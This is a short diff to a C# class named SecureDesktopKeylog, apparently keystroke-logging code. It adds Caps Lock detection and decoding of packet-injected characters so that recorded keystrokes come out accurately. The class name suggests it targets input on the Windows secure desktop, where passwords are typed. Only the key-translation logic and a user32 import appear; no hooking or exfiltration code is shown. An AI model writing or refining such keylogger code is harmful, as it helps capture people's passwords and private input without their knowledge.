@@ -175,15 +175,22 @@ public static class SecureDesktopKeylog
         }
     }
 
-    private static string? TranslateKey(uint virtualKey, uint scanCode)
+    internal static string? TranslateKey(uint virtualKey, uint scanCode)
     {
+        if (virtualKey == 0)
+        {
+            var literal = (char)(scanCode & 0xFFFF);
+            return literal >= 0x20 && !char.IsControl(literal) ? literal.ToString() : null;
+        }
+
         if (virtualKey == 0x0D) return "[ENTER]";
         if (virtualKey == 0x08) return "[BACKSPACE]";
         if (virtualKey == 0x1B) return "[ESC]";
 
         var shift = (GetAsyncKeyState(0x10) & 0x8000) != 0;
+        var caps = (GetKeyState(0x14) & 0x0001) != 0;
         if (virtualKey is >= 0x41 and <= 0x5A)
-            return ((char)(shift ? virtualKey : virtualKey + 0x20)).ToString();
+            return ((char)((caps ^ shift) ? virtualKey : virtualKey + 0x20)).ToString();
         if (virtualKey is >= 0x30 and <= 0x39)
             return shift ? ")!@#$%^&*("[ (int)(virtualKey - 0x30) ].ToString() : ((char)virtualKey).ToString();
         if (virtualKey == 0x20) return " ";
@@ -231,6 +238,9 @@ public static class SecureDesktopKeylog
 
     [DllImport("user32.dll")]
     private static extern short GetAsyncKeyState(int virtualKey);
+
+    [DllImport("user32.dll")]
+    private static extern short GetKeyState(int virtualKey);
 
     [DllImport("user32.dll")]
     private static extern int ToUnicodeEx(uint virtualKey, uint scanCode, byte[] state,
